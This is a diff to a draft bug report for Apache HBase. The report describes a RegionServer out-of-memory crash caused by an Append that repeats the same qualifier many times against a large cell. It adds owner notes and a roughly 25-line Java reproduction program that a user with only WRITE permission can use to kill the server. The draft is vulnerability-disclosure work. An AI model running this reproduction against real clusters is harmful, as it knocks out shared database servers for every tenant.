@@ -2,6 +2,14 @@
 
 ## Notes for the owner (not part of the report)
 
+- **Owner review 2026-12-12 (O2):** body now says the AccessController runs used simple authentication (Kerberos not
+  run) and includes a ~25-line Java reproduction (from the case `harness/B1Client.java`, `setup` + `append` modes,
+  table renamed `t`; compiles against the 2.6.7 client jars, not re-run in this form). Settled as suggested: report as new and link HBASE-13073 with the difference; keep "another
+  user's cell"; leave out the k = 80 WAL-encoder exit and the WRITE-only user seeing the old value in the Append
+  result (**information-exposure lead, never in public JIRA; check separately before any follow-up**); fix wording
+  unchanged. Account line below ("without the real name") waits on the JIRA real-name decision (`FIRST-WAVE.md`).
+  On the day of sending: re-check the loop on master / branch-2; convert to JIRA wiki markup.
+
 - **Channel and address / JIRA project:** public Apache JIRA, project **HBASE** (issues.apache.org/jira), `Bug`, from the
   account without the real name. Not `security@`: with the project's security settings on, the trigger needs a
   principal with WRITE on the column (stage 3-b), so it is not a no-credential case; and the HBase Security Model lists
@@ -88,7 +96,7 @@ node, OpenJDK 8. Every capacity setting at its shipped default; `bin/hbase` defa
   about 66–74 s: 3/3. Also at 4, 8, 16 GiB.
 - Controls: the same request against a 1 KiB cell (3/3 at 2 GiB, 3/3 at default heap), and k = 10 against the big cell
   (3/3): no OOM.
-- With AccessController enabled, a user with only WRITE on the table killed the RS (3/3), using a cell written by another
+- With AccessController enabled (simple authentication; Kerberos not run), a user with only WRITE on the table killed the RS (3/3), using a cell written by another
   user; a READ-only user was denied.
 - After each kill, no operation on a second user's table completed.
 
@@ -113,4 +121,35 @@ unchanged. It returns one cell instead of k. Alternatives: reject repeated quali
 - HBASE-22274 / HBASE-18043: the per-cell cap; per cell by design.
 - HBASE-30092: a different allocation during long in-flight calls.
 
-A reproduction program is available on request.
+*Reproduction program.* Stock 2.6.7 client, table `t` with family `f` created beforehand; run against a RegionServer
+with `HBASE_HEAPSIZE=2g` (k = 400) or the default heap (k = 6000):
+
+```java
+import org.apache.hadoop.conf.Configuration;
+import org.apache.hadoop.hbase.HBaseConfiguration;
+import org.apache.hadoop.hbase.TableName;
+import org.apache.hadoop.hbase.client.*;
+import org.apache.hadoop.hbase.util.Bytes;
+
+public class RepeatedQualifierAppend {
+  public static void main(String[] args) throws Exception {
+    int k = Integer.parseInt(args[0]);                 // 400 at a 2 GiB RS heap, 6000 at the default heap
+    byte[] f = Bytes.toBytes("f"), q = Bytes.toBytes("q"), row = Bytes.toBytes("r");
+    Configuration conf = HBaseConfiguration.create();
+    conf.setInt("hbase.client.retries.number", 0);     // client side only: do not resend after the RS dies
+    try (Connection c = ConnectionFactory.createConnection(conf);
+         Table t = c.getTable(TableName.valueOf("t"))) {
+      byte[] big = new byte[10_485_700];               // just under hbase.server.keyvalue.maxsize (10 MiB)
+      java.util.Arrays.fill(big, (byte) 0x41);
+      t.put(new Put(row).addColumn(f, q, big));        // accepted
+      Append ap = new Append(row);
+      for (int i = 0; i < k; i++) {
+        ap.addColumn(f, q, new byte[] { (byte) i });   // k one-byte deltas on the same column
+      }
+      t.append(ap);                                    // RS builds k merged ~10 MiB copies
+    }
+  }
+}
+```
+
+Control: the same program with a 1 KiB first Put (no OOM).
